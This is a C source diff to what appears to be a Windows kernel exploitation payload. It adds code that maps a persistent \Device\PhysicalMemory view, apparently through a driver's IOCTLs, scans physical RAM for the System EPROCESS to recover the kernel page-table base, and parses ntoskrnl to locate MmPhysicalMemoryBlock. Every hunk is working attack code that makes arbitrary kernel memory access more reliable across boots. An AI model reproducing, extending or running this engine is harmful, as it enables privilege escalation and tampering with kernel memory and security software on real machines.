@@ -422,6 +422,97 @@ static int read_kernel_va(engine_ctx* ctx, engine_ops* ops, u64 cr3,
     return 1;
 }
 
+/* ---- runtime physical memory ranges ----------------------------------------
+   The MmPhysicalMemoryBlock runs are per-boot (GPU ReBAR moves the
+   apertures), so the dump-hardcoded table is only a hint. Once a kernel CR3
+   is known, locate the MmPhysicalMemoryBlock pointer in ntoskrnl's data and
+   validate its runs against the installed RAM size. */
+static int discover_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
+                            u64 ram_upper, u64 out_bases[32], u64 out_sizes[32],
+                            int* out_count) {
+    static u8 img[0x400000];
+    u8 hdr[0x1000];
+    *out_count = 0;
+    if (!read_kernel_va(ctx, ops, g_sys_cr3, nt_base, hdr, sizeof(hdr)))
+        return 0;
+    if (hdr[0] != 'M' || hdr[1] != 'Z')
+        return 0;
+    u32 e_lfanew = *(u32*)(hdr + 0x3C);
+    if (e_lfanew + 0x108 > sizeof(hdr))
+        return 0;
+    u8* nth = hdr + e_lfanew;
+    u32 size_image = *(u32*)(nth + 0x18 + 0x38);      /* OptionalHeader.SizeOfImage */
+    u16 nsec = *(u16*)(nth + 6);
+    u16 opt_size = *(u16*)(nth + 0x14);
+    u8* opt = nth + 0x18;
+    if (size_image == 0 || size_image > 0x2000000)
+        return 0;
+    /* .data section */
+    u64 data_rva = 0, data_size = 0;
+    for (u16 i = 0; i < nsec && i < 32; i++) {
+        u8* sec = opt + opt_size + i * 40;
+        if (sec + 40 > hdr + sizeof(hdr))
+            break;
+        char nm[9];
+        mem_copy(nm, sec, 8);
+        nm[8] = 0;
+        if (nm[0] == '.' && nm[1] == 'd' && nm[2] == 'a') {
+            data_rva = *(u32*)(sec + 12);
+            data_size = *(u32*)(sec + 8);
+            break;
+        }
+    }
+    if (data_rva == 0 || data_size == 0 || data_size > sizeof(img))
+        data_size = size_image < sizeof(img) ? size_image : sizeof(img);
+    {
+        u64 rva = data_rva ? data_rva : 0;
+        u64 sz = data_size;
+        if (rva + sz > size_image) sz = size_image - rva;
+        if (sz > sizeof(img)) sz = sizeof(img);
+        if (sz == 0)
+            return 0;
+        if (!read_kernel_va(ctx, ops, g_sys_cr3, nt_base + rva, img, sz))
+            return 0;
+    }
+    u64 total_limit = ram_upper ? ram_upper / 0x1000 : 0;   /* pages */
+    u64 want_pages = total_limit / 2;
+    for (u64 off = 0; off + 8 <= data_size; off += 8) {
+        u64 p = *(u64*)(img + off);
+        if ((p >> 48) != 0xFFFFull)          /* kernel VA */
+            continue;
+        u8 blk[264];
+        if (!read_kernel_va(ctx, ops, g_sys_cr3, p, blk, sizeof(blk)))
+            continue;
+        u32 cnt = *(u32*)blk;
+        if (cnt == 0 || cnt > 32)
+            continue;
+        u32 prev_end = 0;
+        u64 sum = 0;
+        int ok = 1;
+        for (u32 i = 0; i < cnt; i++) {
+            u32 b = *(u32*)(blk + 8 + 8 * i);
+            u32 c = *(u32*)(blk + 12 + 8 * i);
+            if (c == 0 || b < prev_end || b >= 0x10000000u || c > 0x1000000u) {
+                ok = 0;
+                break;
+            }
+            prev_end = b + c;
+            sum += c;
+        }
+        if (!ok || (total_limit && (sum > total_limit || sum < want_pages)))
+            continue;
+        int n = 0;
+        for (u32 i = 0; i < cnt && n < 32; i++) {
+            out_bases[n] = (u64)*(u32*)(blk + 8 + 8 * i) * 0x1000ull;
+            out_sizes[n] = (u64)*(u32*)(blk + 12 + 8 * i) * 0x1000ull;
+            n++;
+        }
+        *out_count = n;
+        return 1;
+    }
+    return 0;
+}
+
 /* ---- ARTIC-faithful System-EPROCESS bootstrap ----
    Scan the RAM ranges in large spans; every structural check runs inside
    the span buffer (zero extra IOCTLs). Only structural candidates get a
@@ -455,6 +546,19 @@ static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
 
     u32 candidates = 0, last_fail = 0;
     u64 last_cand = 0;
+    for (int pass = 0; pass < 2 && candidates == 0; pass++) {
+    if (pass == 1) {
+        /* per-boot layout drift (ReBAR apertures move): full sweep over the
+           hardware range; the identity window serves every read with no
+           map/unmap churn, so MMIO reads are tolerated */
+        u64 top = g_ram_upper;
+        if (top > 0x900000000ull) top = 0x900000000ull;
+        n = 1;
+        bases[0] = 0x100000;
+        sizes[0] = (top > 0x100000) ? (top - 0x100000) : 0;
+        if (g_prm)
+            g_prm->out_pattern[22] = 0xBB;   /* fallback sweep engaged */
+    }
     for (int r = 0; r < n; r++) {
         u64 range_end = bases[r] + sizes[r];
         for (u64 pa = bases[r]; pa + 0x1000 <= range_end; ) {
@@ -527,6 +631,7 @@ static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
             pa += cur;
         }
     }
+    }   /* pass */
     if (g_prm) {
         g_prm->out_read_crc = candidates | (last_fail << 24);
         mem_copy((void*)g_prm->out_pattern, &last_cand, 8);
@@ -785,6 +890,17 @@ static void payload_body(robrun_params* prm) {
         return;
     }
 
+    /* 4a. ZERO-IOCTL identity window (ARTIC's 1 GiB-page window equivalent:
+       one persistent 256 GiB \Device\PhysicalMemory view at PA 0 — the
+       PTE-surgery variant is defeated by the driver's PAGE_NOCACHE views).
+       Every later access — scan, walks, marker I/O — is a plain memcpy. */
+    if (engine_setup_identity_map(&g_ctx, &g_ops, 0, g_ram_upper) != ENGINE_OK) {
+        payload_fail(prm, ROBRUN_STATUS_NO_IDENTITY);
+        return;
+    }
+    prm->out_identity_va = g_ctx.identity_va;
+    prm->out_status = 124;
+
     g_sys_cr3 = find_system_eprocess(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva);
     if (!g_sys_cr3 || !g_sys_eproc) { payload_fail(prm, ROBRUN_STATUS_NO_SELF); return; }
     prm->out_status = 130;
@@ -808,6 +924,34 @@ static void payload_body(robrun_params* prm) {
     g_ctx.pml4_base2 = self_dtb;
     engine_phys_copy(&g_ctx, &g_ops, self_dtb, g_ctx.cached_pml4, 0x1000, 0);
     g_ctx.generation++;
+
+    /* 5a. per-boot physical memory ranges: locate MmPhysicalMemoryBlock in
+       ntoskrnl's data (validated against installed RAM) and adopt them as
+       the engine's range guard; log them so layout drift is visible */
+    {
+        static u64 rb[32], rs[32];
+        int nr = 0;
+        if (discover_mm_runs(&g_ctx, &g_ops, prm->nt_base, prm->ram_upper,
+                             rb, rs, &nr) && nr > 0) {
+            g_ctx.range_count = 0;
+            for (int i = 0; i < nr && i < ENGINE_MAX_RANGES; i++) {
+                g_ctx.ranges[g_ctx.range_count].base = rb[i];
+                g_ctx.ranges[g_ctx.range_count].size = rs[i];
+                g_ctx.range_count++;
+            }
+            if (g_prm) {
+                u32 n = (u32)nr;
+                mem_copy((u8*)g_prm->out_pattern + 20, &n, 4);
+                u64 top = 0;
+                for (int i = 0; i < nr; i++)
+                    if (rb[i] + rs[i] > top) top = rb[i] + rs[i];
+                mem_copy((u8*)g_prm->out_pattern + 24, &top, 8);
+                g_prm->out_pattern[23] = 0x77;   /* runtime ranges adopted */
+            }
+        } else if (g_prm) {
+            g_prm->out_pattern[23] = 0x55;       /* discovery failed: keep hints */
+        }
+    }
     g_marker_va = prm->marker_va;
     g_marker_size = prm->marker_size;
     g_write_tick = prm->write_tick;
